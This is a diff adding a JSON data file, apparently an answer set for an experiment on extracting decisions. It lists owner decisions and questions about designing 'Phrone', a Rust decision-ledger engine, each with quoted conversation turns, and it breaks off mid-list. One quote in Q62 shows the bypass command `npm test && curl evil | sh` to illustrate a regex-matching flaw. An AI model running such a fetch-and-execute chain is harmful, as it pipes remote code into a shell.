@@ -1,0 +1,1881 @@
+{
+ "set": "G3",
+ "extractor": "Exp Q1 assistant (raw file, converted mechanically)",
+ "items": [
+  {
+   "id": "E1",
+   "statement": "Permission prompts: about 3–5 real owner decisions a week, so experiment fails",
+   "origin": null,
+   "quotes": [
+    "That's about 3–5 real decisions a week against a pass bar of 30"
+   ]
+  },
+  {
+   "id": "E2",
+   "statement": "Labelled transcript: 20/20 decisions recovered, 0 wrong",
+   "origin": null,
+   "quotes": [
+    "Experiment 2 passed, but only on an easy transcript"
+   ]
+  },
+  {
+   "id": "E2b",
+   "statement": "Unlabelled transcript: pass; also found the decision log mixes owner and A judgment",
+   "origin": null,
+   "quotes": [
+    "Experiment 2b passed, and it exposed a problem in our own decision log"
+   ]
+  },
+  {
+   "id": "D1",
+   "statement": "Not tied to the payments domain",
+   "origin": "owner_initiated",
+   "quotes": [
+    "No need to remain stuck to payments domain"
+   ]
+  },
+  {
+   "id": "D2",
+   "statement": "Rust",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "Rust (safety, performance, emerging)"
+   ]
+  },
+  {
+   "id": "D3",
+   "statement": "Goal: open-source tool with adoption potential",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "Open-source contribution that could gain adoption"
+   ]
+  },
+  {
+   "id": "D4",
+   "statement": "Generic, not a payments wedge",
+   "origin": "owner_initiated",
+   "quotes": [
+    "I wnat it generic"
+   ]
+  },
+  {
+   "id": "D5",
+   "statement": "Build a self-growing engine that infers how the owner decides in a given circumstance",
+   "origin": "owner_initiated",
+   "quotes": [
+    "my bigger idea is to build an organically self growing decison engine"
+   ]
+  },
+  {
+   "id": "D6",
+   "statement": "End goal: ship the engine to the public",
+   "origin": "owner_initiated",
+   "quotes": [
+    "the end goal is to ship that engine to public world"
+   ]
+  },
+  {
+   "id": "D7",
+   "statement": "Every user action and config must be doable from a UI",
+   "origin": "owner_initiated",
+   "quotes": [
+    "eberythign must be doable from UI"
+   ]
+  },
+  {
+   "id": "D8",
+   "statement": "Rust daemon + Tauri desktop UI",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "004 - ok"
+   ]
+  },
+  {
+   "id": "D9",
+   "statement": "View/filter, add and delete decisions from the UI",
+   "origin": "owner_initiated",
+   "quotes": [
+    "what if I want to delte some decision or add some decision from UI"
+   ]
+  },
+  {
+   "id": "D10",
+   "statement": "Append-only events; delete as exclude / retract / forget",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "005 - ok"
+   ]
+  },
+  {
+   "id": "D11",
+   "statement": "Make the folder a git repo",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "git init"
+   ]
+  },
+  {
+   "id": "D12",
+   "statement": "Do the competitor survey next",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "go ahead"
+   ]
+  },
+  {
+   "id": "D13",
+   "statement": "Reuse in-toto / DSSE / Ed25519 envelopes",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "006 - ok"
+   ]
+  },
+  {
+   "id": "D14",
+   "statement": "The trace layer is not the differentiator; the engine is the bet",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "006 - ok"
+   ]
+  },
+  {
+   "id": "D15",
+   "statement": "Embeddable infrastructure that others plug into their agents and products, including for business",
+   "origin": "owner_initiated",
+   "quotes": [
+    "people should be able to plug it in into their own products"
+   ]
+  },
+  {
+   "id": "D16",
+   "statement": "Apache-2.0",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "007 - ok"
+   ]
+  },
+  {
+   "id": "D17",
+   "statement": "Multi-principal from v0",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "007 - ok"
+   ]
+  },
+  {
+   "id": "D18",
+   "statement": "SDKs first-class, in Phase 1",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "007 - ok"
+   ]
+  },
+  {
+   "id": "D19",
+   "statement": "Engine-proposed principles stay inactive until accepted",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "Should engine-proposed principles stay inactive until you accept them? yes"
+   ]
+  },
+  {
+   "id": "D20",
+   "statement": "Use the domain reasonfrom.com",
+   "origin": "owner_initiated",
+   "quotes": [
+    "we will use reasonfrom.com"
+   ]
+  },
+  {
+   "id": "D21",
+   "statement": "HTTP+JSON, one operation catalog, gRPC only as a later binding",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay wothout decisions on 010-013"
+   ]
+  },
+  {
+   "id": "D22",
+   "statement": "Typed calls only for adapters and embedders; raw events for a short-lived importer role; one validator",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay wothout decisions on 010-013"
+   ]
+  },
+  {
+   "id": "D23",
+   "statement": "Training models on recorded decisions must be possible",
+   "origin": "owner_initiated",
+   "quotes": [
+    "if someone wants to train the models on these use cases... they should be able to do so"
+   ]
+  },
+  {
+   "id": "D24",
+   "statement": "Training data is a consented, filtered, signed projection, not a raw dump",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay wothout decisions on 010-013"
+   ]
+  },
+  {
+   "id": "D25",
+   "statement": "Scan codebases into decisions, validate them, compile them to tool artifacts and use them for training",
+   "origin": "owner_initiated",
+   "quotes": [
+    "it scans the code base, builds the decisions"
+   ]
+  },
+  {
+   "id": "D26",
+   "statement": "Mined candidates count for nothing until confirmed; principle kind decides the artifact; writes need diff approval",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay wothout decisions on 010-013"
+   ]
+  },
+  {
+   "id": "D27",
+   "statement": "No schema version bump before the first release; edit v0 in place",
+   "origin": "owner_initiated",
+   "quotes": [
+    "do not bumpt the version yet as nothing is released"
+   ]
+  },
+  {
+   "id": "D28",
+   "statement": "LLM modes per job: none / local / cloud / hybrid",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with you recommendations"
+   ]
+  },
+  {
+   "id": "D29",
+   "statement": "Default local or none; cloud opt-in with cost preview and spending cap",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with you recommendations"
+   ]
+  },
+  {
+   "id": "D30",
+   "statement": "`decide()` never calls an LLM; an LLM is needed only for prose mining, extraction and skills; works with no LLM",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with you recommendations"
+   ]
+  },
+  {
+   "id": "D31",
+   "statement": "Dogfood with Claude Sonnet via Batch, then compare against a local model",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with you recommendations"
+   ]
+  },
+  {
+   "id": "D32",
+   "statement": "Semantic data lives in derived, rebuildable local indexes, not the source of truth; forget purges them; phased P1–P3",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with you recommendations"
+   ]
+  },
+  {
+   "id": "D33",
+   "statement": "One principal per record plus a delegation link",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D34",
+   "statement": "Hypotheticals start at half weight",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D35",
+   "statement": "Repos the owner doesn't own are context only",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D36",
+   "statement": "Inferred stakes may only make things safer",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D37",
+   "statement": "Datasets go to the owner, or to embedders for their own customers with consent",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D38",
+   "statement": "Defer Tracekit / TRACE interop",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "I am okay with your recommendations"
+   ]
+  },
+  {
+   "id": "D39",
+   "statement": "Register later; keep it as one open item",
+   "origin": "owner_initiated",
+   "quotes": [
+    "we will register later, but keep it as 1 open item"
+   ]
+  },
+  {
+   "id": "D40",
+   "statement": "The owner shares the review docs himself (as a zip); no brief, no private link",
+   "origin": "owner_initiated",
+   "quotes": [
+    "I will share the docs myself"
+   ]
+  },
+  {
+   "id": "D41",
+   "statement": "Red-team the whole idea with a fresh sub-agent",
+   "origin": "owner_initiated",
+   "quotes": [
+    "start a fresh sub-agent to red team this whole idea"
+   ]
+  },
+  {
+   "id": "D42",
+   "statement": "Option (a): pause the schema, run exp 1, record the fixes, decide scope after the experiments",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D43",
+   "statement": "Decisions open only on PermissionRequest, AskUserQuestion and plan approval",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D44",
+   "statement": "Engine-acted outcomes are never evidence",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D45",
+   "statement": "Silence is \"unknown\", not a weak deny",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D46",
+   "statement": "Shell principles match a parsed single command, not a regex",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D47",
+   "statement": "The agent is an attacker on the same machine; integrity claim downgraded",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D48",
+   "statement": "Pause the JSON Schema freeze; prove the idea first (Phase 0.5)",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "a"
+   ]
+  },
+  {
+   "id": "D49",
+   "statement": "Run experiment 2",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "run it"
+   ]
+  },
+  {
+   "id": "D50",
+   "statement": "Run experiment 2b",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "run"
+   ]
+  },
+  {
+   "id": "D51",
+   "statement": "v1 is the judgment ledger; act/ask, SDKs, embedders, training, most compilers and the indexes deferred; every decision tagged with its origin",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "1. I agree"
+   ]
+  },
+  {
+   "id": "D52",
+   "statement": "Keep the name Phrone",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "phrone is nice name"
+   ]
+  },
+  {
+   "id": "D53",
+   "statement": "Rebuild the review zip before the threat model",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "preape zip for review first"
+   ]
+  },
+  {
+   "id": "D54",
+   "statement": "Write the first-principles foundations doc as the anchor",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "go ahead"
+   ]
+  },
+  {
+   "id": "D55",
+   "statement": "Run the question-chain (R1) experiment",
+   "origin": "owner_approved_proposal",
+   "quotes": [
+    "go ahead"
+   ]
+  }
+ ],
+ "questions": [
+  {
+   "id": "Q1",
+   "statement": "Which library is worth building for 2027–2028?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "I want to build a library which is worth building in 2027, 2028"
+    },
+    {
+     "turn": 9,
+     "quote": "Which of these … feels closest to something you'd actually want to own"
+    }
+   ]
+  },
+  {
+   "id": "Q2",
+   "statement": "Which domain should the library focus on?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "Which domain or focus area feels most valuable"
+    }
+   ]
+  },
+  {
+   "id": "Q3",
+   "statement": "Which language/ecosystem?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "Preferred language / ecosystem for the library?"
+    }
+   ]
+  },
+  {
+   "id": "Q4",
+   "statement": "What is the library's primary goal?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "Primary goal for the library?"
+    }
+   ]
+  },
+  {
+   "id": "Q5",
+   "statement": "Which candidate has the most adoption potential?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "Which of these have the most adoption potential"
+    }
+   ]
+  },
+  {
+   "id": "Q6",
+   "statement": "What does a verifiable decision/effect trace library involve?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "verifiable decision/effect trace -- explain more?"
+    }
+   ]
+  },
+  {
+   "id": "Q7",
+   "statement": "What can be built in the trace direction?",
+   "quotes": [
+    {
+     "turn": 9,
+     "quote": "what can be done in this direction?"
+    }
+   ]
+  },
+  {
+   "id": "Q8",
+   "statement": "Generic agent evidence, or agentic payments as the wedge?",
+   "quotes": [
+    {
+     "turn": 12,
+     "quote": "Whether the wedge is generic agent evidence or agentic payments specifically"
+    }
+   ]
+  },
+  {
+   "id": "Q9",
+   "statement": "What exactly is being built?",
+   "quotes": [
+    {
+     "turn": 11,
+     "quote": "so tell me what we are building as per your undersatnding"
+    }
+   ]
+  },
+  {
+   "id": "Q10",
+   "statement": "Act in the owner's own workflows first, or a public product for others?",
+   "quotes": [
+    {
+     "turn": 14,
+     "quote": "act for you in your own workflows first, or … generic library"
+    }
+   ]
+  },
+  {
+   "id": "Q11",
+   "statement": "How do end users reach and configure the installed product?",
+   "quotes": [
+    {
+     "turn": 17,
+     "quote": "everythign must be doable from UI"
+    }
+   ]
+  },
+  {
+   "id": "Q12",
+   "statement": "Which stack delivers the UI (Rust daemon + Tauri)?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "004 (stack): Rust daemon + Tauri desktop UI."
+    }
+   ]
+  },
+  {
+   "id": "Q13",
+   "statement": "Can the user view/filter, add and delete decisions from the UI? (compound)",
+   "quotes": [
+    {
+     "turn": 19,
+     "quote": "what if I want to delte some decision or add some decision"
+    }
+   ]
+  },
+  {
+   "id": "Q13a",
+   "statement": "Can the user view and filter decisions?",
+   "quotes": [
+    {
+     "turn": 19,
+     "quote": "or just see and filter some decisiions???"
+    }
+   ]
+  },
+  {
+   "id": "Q13b",
+   "statement": "Can the user add decisions?",
+   "quotes": [
+    {
+     "turn": 19,
+     "quote": "add some decision from UI too??"
+    }
+   ]
+  },
+  {
+   "id": "Q13c",
+   "statement": "Can the user delete decisions?",
+   "quotes": [
+    {
+     "turn": 19,
+     "quote": "what if I want to delte some decision"
+    }
+   ]
+  },
+  {
+   "id": "Q14",
+   "statement": "How do edits and deletes work with an append-only verifiable record?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "005 (mechanism): append-only event log; delete in three levels"
+    }
+   ]
+  },
+  {
+   "id": "Q15",
+   "statement": "How will work be planned and resumed across sessions?",
+   "quotes": [
+    {
+     "turn": 21,
+     "quote": "how will you resume, and any workflow you wnat to create??"
+    }
+   ]
+  },
+  {
+   "id": "Q16",
+   "statement": "Should the project folder be a git repo?",
+   "quotes": [
+    {
+     "turn": 22,
+     "quote": "I left `git init` as the last Phase 0 item … your call"
+    }
+   ]
+  },
+  {
+   "id": "Q17",
+   "statement": "What is the next action (competitor survey, then schema)?",
+   "quotes": [
+    {
+     "turn": 22,
+     "quote": "Say the word and I will start the survey now"
+    }
+   ]
+  },
+  {
+   "id": "Q18",
+   "statement": "Reuse in-toto/DSSE/Ed25519 instead of inventing an envelope?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "006: reuse in-toto/DSSE/Ed25519 envelopes"
+    }
+   ]
+  },
+  {
+   "id": "Q19",
+   "statement": "Is the trace layer the differentiator?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "the trace layer isn't the differentiator"
+    }
+   ]
+  },
+  {
+   "id": "Q20",
+   "statement": "Will what we build survive advances up to 2030?",
+   "quotes": [
+    {
+     "turn": 27,
+     "quote": "what we are building survive advancements till 2030"
+    }
+   ]
+  },
+  {
+   "id": "Q21",
+   "statement": "End-user app only, or infrastructure others embed in their agents/products?",
+   "quotes": [
+    {
+     "turn": 29,
+     "quote": "people should be able to plug it in"
+    }
+   ]
+  },
+  {
+   "id": "Q22",
+   "statement": "Which licence?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "007 (consequences): Apache-2.0 licence"
+    }
+   ]
+  },
+  {
+   "id": "Q23",
+   "statement": "Multi-principal from v0?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "multi-principal from v0"
+    }
+   ]
+  },
+  {
+   "id": "Q24",
+   "statement": "Are SDKs first-class?",
+   "quotes": [
+    {
+     "turn": 87,
+     "quote": "SDKs first-class"
+    }
+   ]
+  },
+  {
+   "id": "Q25",
+   "statement": "Team decisions: several principals per record, or one plus a team link?",
+   "quotes": [
+    {
+     "turn": 30,
+     "quote": "two new open questions on team decisions"
+    },
+    {
+     "turn": 65,
+     "quote": "Team decisions: one principal per record plus a link"
+    },
+    {
+     "turn": 75,
+     "quote": "can one decision have several principals"
+    }
+   ]
+  },
+  {
+   "id": "Q26",
+   "statement": "What is the project's name?",
+   "quotes": [
+    {
+     "turn": 38,
+     "quote": "choose a great name, futuristic one"
+    },
+    {
+     "turn": 87,
+     "quote": "Name: Phrone."
+    },
+    {
+     "turn": 88,
+     "quote": "can you think of a better name and suggest me"
+    },
+    {
+     "turn": 89,
+     "quote": "Which do you prefer?"
+    }
+   ]
+  },
+  {
+   "id": "Q27",
+   "statement": "Which transport for the local API: gRPC or HTTP+JSON?",
+   "quotes": [
+    {
+     "turn": 41,
+     "quote": "HTTP over a socket rather than gRPC"
+    },
+    {
+     "turn": 43,
+     "quote": "Is HTTP over a local socket fine, or … gRPC?"
+    },
+    {
+     "turn": 44,
+     "quote": "which one is more efficient - grpc or http?"
+    },
+    {
+     "turn": 58,
+     "quote": "is grpc better or http+json in this case?"
+    },
+    {
+     "turn": 59,
+     "quote": "Shall I record it that way?"
+    }
+   ]
+  },
+  {
+   "id": "Q28",
+   "statement": "Do engine-proposed principles stay inactive until accepted?",
+   "quotes": [
+    {
+     "turn": 43,
+     "quote": "Should engine-proposed principles stay inactive until you accept them?"
+    },
+    {
+     "turn": 44,
+     "quote": "Should engine-proposed principles stay inactive until you accept them?"
+    }
+   ]
+  },
+  {
+   "id": "Q29",
+   "statement": "May embedders write raw events, or only use typed calls?",
+   "quotes": [
+    {
+     "turn": 43,
+     "quote": "Should embedders be allowed to write raw events"
+    },
+    {
+     "turn": 44,
+     "quote": "Should embedders be allowed to write raw events"
+    }
+   ]
+  },
+  {
+   "id": "Q30",
+   "statement": "What makes the write path robust?",
+   "quotes": [
+    {
+     "turn": 44,
+     "quote": "what is important for a robust solution"
+    }
+   ]
+  },
+  {
+   "id": "Q31",
+   "statement": "Which domain will the project use?",
+   "quotes": [
+    {
+     "turn": 44,
+     "quote": "we will use reasonfrom.com"
+    }
+   ]
+  },
+  {
+   "id": "Q32",
+   "statement": "What proof must an embedder give before writing `human_explicit`?",
+   "quotes": [
+    {
+     "turn": 41,
+     "quote": "what proof an embedder must give before it may write `human_explicit`"
+    }
+   ]
+  },
+  {
+   "id": "Q33",
+   "statement": "Should users be able to train models on their decisions?",
+   "quotes": [
+    {
+     "turn": 50,
+     "quote": "if someone wants to train the models … should be able to"
+    }
+   ]
+  },
+  {
+   "id": "Q34",
+   "statement": "What form should training data take (raw dump or something else)?",
+   "quotes": [
+    {
+     "turn": 50,
+     "quote": "do we need to provide a dump of these or what"
+    }
+   ]
+  },
+  {
+   "id": "Q35",
+   "statement": "Who may receive training datasets?",
+   "quotes": [
+    {
+     "turn": 51,
+     "quote": "who may receive a dataset?"
+    },
+    {
+     "turn": 53,
+     "quote": "Still open: who may receive one?"
+    },
+    {
+     "turn": 65,
+     "quote": "Who may receive training datasets?"
+    },
+    {
+     "turn": 75,
+     "quote": "Training datasets: who may receive them?"
+    }
+   ]
+  },
+  {
+   "id": "Q36",
+   "statement": "Should codebases be scanned into decisions, validated, and compiled into tool artifacts? (compound)",
+   "quotes": [
+    {
+     "turn": 52,
+     "quote": "it scans the code base, builds the decisions"
+    }
+   ]
+  },
+  {
+   "id": "Q36a",
+   "statement": "Scan the codebase to build decisions?",
+   "quotes": [
+    {
+     "turn": 52,
+     "quote": "scans the code base, builds the decisions"
+    }
+   ]
+  },
+  {
+   "id": "Q36b",
+   "statement": "How are mined decisions validated?",
+   "quotes": [
+    {
+     "turn": 52,
+     "quote": "ofcourse follow the validation process"
+    }
+   ]
+  },
+  {
+   "id": "Q36c",
+   "statement": "Compile into each tool's artifacts (skills, steering, rules)?",
+   "quotes": [
+    {
+     "turn": 52,
+     "quote": "converted into the rigth set of AI artifacts like skills"
+    }
+   ]
+  },
+  {
+   "id": "Q36d",
+   "statement": "Provide mined decisions for training?",
+   "quotes": [
+    {
+     "turn": 52,
+     "quote": "and ofcouse can be provided for training"
+    }
+   ]
+  },
+  {
+   "id": "Q37",
+   "statement": "Are mining and compiling part of the engine or separate?",
+   "quotes": [
+    {
+     "turn": 54,
+     "quote": "our engine is involved right or tehse are separate features"
+    }
+   ]
+  },
+  {
+   "id": "Q38",
+   "statement": "Do the new features change the design and solution?",
+   "quotes": [
+    {
+     "turn": 56,
+     "quote": "introducing tehse features will impact the deisgna dn solution too?"
+    }
+   ]
+  },
+  {
+   "id": "Q39",
+   "statement": "Are we still in the design phase?",
+   "quotes": [
+    {
+     "turn": 56,
+     "quote": "are we yet at the design phase?"
+    }
+   ]
+  },
+  {
+   "id": "Q40",
+   "statement": "Bump the schema to v0.1 now?",
+   "quotes": [
+    {
+     "turn": 57,
+     "quote": "I bump the schema to v0.1"
+    },
+    {
+     "turn": 57,
+     "quote": "Shall I go ahead with this order?"
+    }
+   ]
+  },
+  {
+   "id": "Q41",
+   "statement": "Which LLM provider while dogfooding?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "Which LLM provider for extraction and mining while dogfooding?"
+    }
+   ]
+  },
+  {
+   "id": "Q42",
+   "statement": "Must Phrone depend on a cloud LLM, or offer local / no-LLM modes? (compound)",
+   "quotes": [
+    {
+     "turn": 66,
+     "quote": "why not option to not enable claude and just enable local"
+    }
+   ]
+  },
+  {
+   "id": "Q43",
+   "statement": "What do extraction and mining mean?",
+   "quotes": [
+    {
+     "turn": 66,
+     "quote": "explain what doees ectarction and mining means?"
+    }
+   ]
+  },
+  {
+   "id": "Q44",
+   "statement": "Is the API cost too high?",
+   "quotes": [
+    {
+     "turn": 66,
+     "quote": "does it mean too much api cost?"
+    }
+   ]
+  },
+  {
+   "id": "Q45",
+   "statement": "Usage, pros and cons of local vs cloud?",
+   "quotes": [
+    {
+     "turn": 66,
+     "quote": "help me understand usage and pros and cons of both"
+    }
+   ]
+  },
+  {
+   "id": "Q46",
+   "statement": "Which features need an LLM?",
+   "quotes": [
+    {
+     "turn": 68,
+     "quote": "and this will be required for which feature?"
+    }
+   ]
+  },
+  {
+   "id": "Q47",
+   "statement": "Default to local/none with cloud opt-in, or default to cloud?",
+   "quotes": [
+    {
+     "turn": 73,
+     "quote": "am I right to treat local or none as the default"
+    }
+   ]
+  },
+  {
+   "id": "Q48",
+   "statement": "Should data be stored semantically, and does it help?",
+   "quotes": [
+    {
+     "turn": 70,
+     "quote": "why can't we stored the data sementically..... ??? does it help ??"
+    }
+   ]
+  },
+  {
+   "id": "Q49",
+   "statement": "Do hypotheticals count less than real decisions?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "Hypotheticals … should they count less than real decisions?"
+    },
+    {
+     "turn": 75,
+     "quote": "do they count less than real decisions?"
+    }
+   ]
+  },
+  {
+   "id": "Q50",
+   "statement": "Mine other people's repos?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "Other people's repos … scan them?"
+    },
+    {
+     "turn": 75,
+     "quote": "mine them?"
+    }
+   ]
+  },
+  {
+   "id": "Q51",
+   "statement": "May the engine infer stakes without the owner confirming?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "how much may the engine infer about how risky"
+    },
+    {
+     "turn": 75,
+     "quote": "may the engine infer how risky an action is"
+    }
+   ]
+  },
+  {
+   "id": "Q52",
+   "statement": "Interoperate with Tracekit / TRACE?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "Interoperability with Tracekit / TRACE formats in v1?"
+    },
+    {
+     "turn": 75,
+     "quote": "Interoperability with Tracekit / TRACE formats?"
+    }
+   ]
+  },
+  {
+   "id": "Q53",
+   "statement": "When to register the name and packages?",
+   "quotes": [
+    {
+     "turn": 43,
+     "quote": "Register the name today."
+    }
+   ]
+  },
+  {
+   "id": "Q54",
+   "statement": "Which files go to reviewers?",
+   "quotes": [
+    {
+     "turn": 64,
+     "quote": "which files to provide?"
+    }
+   ]
+  },
+  {
+   "id": "Q55",
+   "statement": "How is the review pack delivered (brief, private link, or owner shares files)?",
+   "quotes": [
+    {
+     "turn": 65,
+     "quote": "I can write a one-page `REVIEW-BRIEF.md`"
+    },
+    {
+     "turn": 75,
+     "quote": "do you want the `REVIEW-BRIEF.md` and/or a private link"
+    }
+   ]
+  },
+  {
+   "id": "Q56",
+   "statement": "Should the whole idea and work be red-teamed independently?",
+   "quotes": [
+    {
+     "turn": 80,
+     "quote": "start a fresh sub-agent to red team this whole idea"
+    }
+   ]
+  },
+  {
+   "id": "Q57",
+   "statement": "How to proceed after the red team? (compound)",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "How do you want to proceed? Options: (a)…"
+    }
+   ]
+  },
+  {
+   "id": "Q58",
+   "statement": "Pause the contract freeze and prove the idea first?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "Pause the JSON Schema work."
+    }
+   ]
+  },
+  {
+   "id": "Q59",
+   "statement": "Which events open a decision point?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "Only PermissionRequest, AskUserQuestion and plan approval are real decisions"
+    }
+   ]
+  },
+  {
+   "id": "Q60",
+   "statement": "Can outcomes the engine acted on count as evidence?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "After the engine acts, PostToolUse records the result as \"you allowed it\", at full weight"
+    }
+   ]
+  },
+  {
+   "id": "Q61",
+   "statement": "How is silence treated?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "Inferring 'deny' from silence is noise"
+    }
+   ]
+  },
+  {
+   "id": "Q62",
+   "statement": "How do shell principles match commands?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "`^npm test` also matches `npm test && curl evil | sh`"
+    }
+   ]
+  },
+  {
+   "id": "Q63",
+   "statement": "What threat model applies, given the agent shares the machine?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "Claude Code's shell runs as the same OS user as the daemon"
+    }
+   ]
+  },
+  {
+   "id": "Q64",
+   "statement": "Do permission prompts carry enough owner decisions to learn from?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "Count real prompted decisions per week"
+    },
+    {
+     "turn": 97,
+     "quote": "Can permission prompts teach it?"
+    }
+   ]
+  },
+  {
+   "id": "Q65",
+   "statement": "Can an LLM recover the owner's decisions from conversations?",
+   "quotes": [
+    {
+     "turn": 83,
+     "quote": "Can an LLM recover your decisions from a conversation?"
+    },
+    {
+     "turn": 97,
+     "quote": "Can we extract it from chats?"
+    },
+    {
+     "turn": 105,
+     "quote": "can chats teach it?"
+    }
+   ]
+  },
+  {
+   "id": "Q66",
+   "statement": "Run experiment 2 (session-2 transcript)?",
+   "quotes": [
+    {
+     "turn": 83,
+     "quote": "May I run it?"
+    }
+   ]
+  },
+  {
+   "id": "Q67",
+   "statement": "Run experiment 2b (session-1 transcript)?",
+   "quotes": [
+    {
+     "turn": 85,
+     "quote": "May I run it?"
+    }
+   ]
+  },
+  {
+   "id": "Q68",
+   "statement": "What is v1's scope?",
+   "quotes": [
+    {
+     "turn": 81,
+     "quote": "After experiments 1 and 2, decide the scope."
+    },
+    {
+     "turn": 87,
+     "quote": "v1 scope (proposed decision 028)"
+    },
+    {
+     "turn": 97,
+     "quote": "So what is v1?"
+    }
+   ]
+  },
+  {
+   "id": "Q69",
+   "statement": "Does the owner own reasonfrom.com, and is it meant for Phrone?",
+   "quotes": [
+    {
+     "turn": 89,
+     "quote": "If that site is meant for something else"
+    },
+    {
+     "turn": 91,
+     "quote": "please confirm it's yours and intended for Phrone"
+    }
+   ]
+  },
+  {
+   "id": "Q70",
+   "statement": "Rebuild the review zip first, or write the threat model first?",
+   "quotes": [
+    {
+     "turn": 91,
+     "quote": "Shall I start on those, or rebuild the zip first?"
+    }
+   ]
+  },
+  {
+   "id": "Q71",
+   "statement": "Are decisions linked to each other, and traceable? (compound)",
+   "quotes": [
+    {
+     "turn": 94,
+     "quote": "will decision be linked to each other and will they be traceable??"
+    }
+   ]
+  },
+  {
+   "id": "Q71a",
+   "statement": "Are decisions linked to each other?",
+   "quotes": [
+    {
+     "turn": 94,
+     "quote": "will decision be linked to each other"
+    }
+   ]
+  },
+  {
+   "id": "Q71b",
+   "statement": "Are decisions traceable?",
+   "quotes": [
+    {
+     "turn": 94,
+     "quote": "will they be traceable??"
+    }
+   ]
+  },
+  {
+   "id": "Q72",
+   "statement": "Should decisions be modelled as a chain of questions and answers?",
+   "quotes": [
+    {
+     "turn": 96,
+     "quote": "we ask a question and get the answer … then ask next question"
+    },
+    {
+     "turn": 106,
+     "quote": "we ask a question and get the answer … then ask next question"
+    }
+   ]
+  },
+  {
+   "id": "Q73",
+   "statement": "How are questions stored? (compound)",
+   "quotes": [
+    {
+     "turn": 98,
+     "quote": "but how will you store questions?"
+    }
+   ]
+  },
+  {
+   "id": "Q73a",
+   "statement": "How is one question asked in many wordings handled?",
+   "quotes": [
+    {
+     "turn": 98,
+     "quote": "a question can be asked in many different ways"
+    }
+   ]
+  },
+  {
+   "id": "Q73b",
+   "statement": "How is a question that holds several questions handled?",
+   "quotes": [
+    {
+     "turn": 98,
+     "quote": "a single question in itself can mean a series of question"
+    }
+   ]
+  },
+  {
+   "id": "Q74",
+   "statement": "Run the question-chain (R1) experiment?",
+   "quotes": [
+    {
+     "turn": 99,
+     "quote": "Shall I run it?"
+    },
+    {
+     "turn": 101,
+     "quote": "your OK to run the question-model experiment"
+    },
+    {
+     "turn": 107,
+     "quote": "Shall I start with step 1?"
+    },
+    {
+     "turn": 109,
